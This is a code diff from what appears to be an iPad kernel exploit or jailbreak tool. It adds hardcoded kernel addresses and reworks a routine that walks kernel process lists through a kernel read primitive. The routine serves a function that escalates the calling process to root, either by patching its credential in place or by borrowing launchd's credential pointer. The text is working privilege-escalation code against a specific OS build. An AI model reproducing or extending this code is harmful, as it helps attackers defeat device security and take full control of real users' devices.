@@ -20,6 +20,8 @@
 
 static const uint64_t kIPad145StaticKernelBase = 0xfffffe000700c000ULL;
 static const uint64_t kIPad145AllProc = 0xfffffe000b6bc540ULL;
+static const uint64_t kIPad145SecondProcList = 0xfffffe000b6bc548ULL;
+static const uint64_t kIPad145KernProcPtr = 0xfffffe0007e9b0b8ULL;
 
 static const uint64_t kProcListNext = 0x0;
 static const uint64_t kProcRo = 0x18;
@@ -142,40 +144,89 @@ static void ScanCredential(uint64_t ucred, uint32_t wanted, krw_log_block_t logg
          wanted, (unsigned long long)ucred, hits.length ? hits : @"(none)");
 }
 
-static BOOL FindProc(uint64_t allproc, pid_t wanted, uint64_t *out,
-                     krw_log_block_t logger)
+static BOOL FindProcInList(uint64_t list_head, NSString *list_name, pid_t wanted,
+                           uint64_t *out, int *entries_out, krw_log_block_t logger)
 {
     uint64_t proc = 0;
-    if (!Read64(allproc, &proc, logger, @"allproc")) {
+    if (krw_kreadbuf(list_head, &proc, sizeof(proc)) != KRWStatusOK) {
+        Emit(logger, @"ROOT %@ head @%#llx read failed: %@", list_name,
+             (unsigned long long)list_head, krw_last_error() ?: @"?");
         return NO;
     }
+    Emit(logger, @"ROOT %@ head @%#llx = %#llx", list_name,
+         (unsigned long long)list_head, (unsigned long long)proc);
+    int count = 0;
     for (int depth = 0; depth < 4096 && proc != 0; depth++) {
         if (!IsKernelPointer(proc)) {
-            Emit(logger, @"ROOT walk stopped: proc %#llx is not a kernel pointer",
-                 (unsigned long long)proc);
-            return NO;
+            Emit(logger, @"ROOT %@ walk stopped at depth %d: %#llx is not a kernel pointer",
+                 list_name, depth, (unsigned long long)proc);
+            break;
         }
-        uint32_t pid = 0;
-        if (krw_kreadbuf(proc + kProcPid, &pid, sizeof(pid)) != KRWStatusOK) {
-            Emit(logger, @"ROOT walk failed reading pid at %#llx: %@",
+        uint64_t pidword = 0, next = 0, ro = 0, owner = 0;
+        if (krw_kreadbuf(proc + kProcPid, &pidword, sizeof(pidword)) != KRWStatusOK) {
+            Emit(logger, @"ROOT %@ pid read failed at %#llx: %@", list_name,
                  (unsigned long long)(proc + kProcPid), krw_last_error() ?: @"?");
-            return NO;
+            break;
+        }
+        if (krw_kreadbuf(proc + kProcListNext, &next, sizeof(next)) != KRWStatusOK) {
+            Emit(logger, @"ROOT %@ next read failed at %#llx: %@", list_name,
+                 (unsigned long long)proc, krw_last_error() ?: @"?");
+            break;
+        }
+        if (krw_kreadbuf(proc + kProcRo, &ro, sizeof(ro)) != KRWStatusOK) {
+            ro = 0;
+        }
+        if (IsKernelPointer(ro) &&
+            krw_kreadbuf(ro, &owner, sizeof(owner)) != KRWStatusOK) {
+            owner = 0;
+        }
+        uint32_t pid = (uint32_t)pidword;
+        count++;
+        if (depth < 12) {
+            Emit(logger, @"ROOT %@[%d] proc=%#llx next=%#llx pid=%u word+4=%#x ro=%#llx owner=%#llx",
+                 list_name, depth, (unsigned long long)proc,
+                 (unsigned long long)next, pid, (unsigned)(pidword >> 32),
+                 (unsigned long long)ro, (unsigned long long)owner);
         }
         if (pid == (uint32_t)wanted) {
-            *out = proc;
-            Emit(logger, @"ROOT found pid %d at proc %#llx (depth %d)",
-                 wanted, (unsigned long long)proc, depth);
+            Emit(logger, @"ROOT found pid %d at proc %#llx in %@ (depth %d)",
+                 wanted, (unsigned long long)proc, list_name, depth);
+            if (out) *out = proc;
+            if (entries_out) *entries_out = count;
             return YES;
-        }
-        uint64_t next = 0;
-        if (krw_kreadbuf(proc + kProcListNext, &next, sizeof(next)) != KRWStatusOK) {
-            Emit(logger, @"ROOT walk failed reading next at %#llx: %@",
-                 (unsigned long long)proc, krw_last_error() ?: @"?");
-            return NO;
         }
         proc = next;
     }
-    Emit(logger, @"ROOT pid %d not found in allproc", wanted);
+    if (entries_out) *entries_out = count;
+    Emit(logger, @"ROOT %@ walk ended: entries=%d", list_name, count);
+    return NO;
+}
+
+static BOOL FindProc(uint64_t slide, pid_t wanted, uint64_t *out,
+                     krw_log_block_t logger)
+{
+    int entries = 0;
+    if (FindProcInList(kIPad145AllProc + slide, @"allproc", wanted, out,
+                       &entries, logger)) {
+        return YES;
+    }
+    if (FindProcInList(kIPad145SecondProcList + slide, @"procList+8", wanted, out,
+                       &entries, logger)) {
+        return YES;
+    }
+    uint64_t kernproc = 0;
+    if (krw_kreadbuf(kIPad145KernProcPtr + slide, &kernproc, sizeof(kernproc)) == KRWStatusOK) {
+        uint64_t pidword = 0;
+        uint32_t kernpid = 0;
+        if (IsKernelPointer(kernproc) &&
+            krw_kreadbuf(kernproc + kProcPid, &pidword, sizeof(pidword)) == KRWStatusOK) {
+            kernpid = (uint32_t)pidword;
+        }
+        Emit(logger, @"ROOT kernproc global @%#llx = %#llx (pid=%u)",
+             (unsigned long long)(kIPad145KernProcPtr + slide),
+             (unsigned long long)kernproc, kernpid);
+    }
+    Emit(logger, @"ROOT pid %d not found in any proc list", wanted);
     return NO;
 }
 
@@ -211,8 +262,9 @@ int KRWIPad145EscalateToRoot(krw_log_block_t logger)
          (unsigned)getegid());
 
     uint64_t allproc = kIPad145AllProc + slide;
+    (void)allproc;
     uint64_t selfProc = 0;
-    if (!FindProc(allproc, getpid(), &selfProc, logger)) {
+    if (!FindProc(slide, getpid(), &selfProc, logger)) {
         return KRWStatusVerificationFailed;
     }
 
@@ -223,6 +275,12 @@ int KRWIPad145EscalateToRoot(krw_log_block_t logger)
         !IsKernelPointer(selfCred)) {
         Emit(logger, @"ROOT FAIL: self proc/ro/ucred chain invalid");
         return KRWStatusVerificationFailed;
+    }
+    uint64_t selfRoOwner = 0;
+    if (Read64(selfRo, &selfRoOwner, logger, @"self.p_ro.owner") &&
+        selfRoOwner != selfProc) {
+        Emit(logger, @"ROOT note: p_ro.owner=%#llx != selfProc=%#llx (offset mismatch or shared ro)",
+             (unsigned long long)selfRoOwner, (unsigned long long)selfProc);
     }
 
     // Validate the credential layout against the live uid before writing.
@@ -288,7 +346,7 @@ int KRWIPad145EscalateToRoot(krw_log_block_t logger)
     // Fallback: borrow launchd's (pid 1) credential pointer.
     Emit(logger, @"ROOT in-place patch did not yield uid 0; trying launchd cred borrow");
     uint64_t launchdProc = 0;
-    if (!FindProc(allproc, 1, &launchdProc, logger)) {
+    if (!FindProc(slide, 1, &launchdProc, logger)) {
         return KRWStatusVerificationFailed;
     }
     uint64_t launchdRo = 0, launchdCred = 0;
